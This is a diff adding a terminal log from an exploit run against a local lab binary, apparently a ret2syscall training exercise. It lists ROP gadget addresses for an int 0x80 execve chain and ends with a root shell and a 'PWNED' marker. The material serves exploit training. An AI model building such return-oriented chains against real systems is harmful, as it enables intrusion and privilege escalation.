@@ -1,0 +1,18 @@
+$ cd basic/ret2syscall && AUTO=1 python3 exploit.py
+# returncode=0
+
+[*] /bin/sh = 0x80be408
+[*] pop eax; ret = 0x80bb196
+[*] pop edx; pop ecx; pop ebx; ret = 0x806eb90
+[*] int 0x80 = 0x8049421
+[x] Starting local process '/lab/targets/ret2syscall'
+[+] Starting local process '/lab/targets/ret2syscall': pid 229
+[x] Receiving all data
+[x] Receiving all data: 0B
+[x] Receiving all data: 39B
+[x] Receiving all data: 57B
+[*] Process '/lab/targets/ret2syscall' stopped with exit code 0 (pid 229)
+[+] Receiving all data: Done (57B)
+uid=0(root) gid=0(root) groups=0(root)
+PWNED_ret2syscall
+
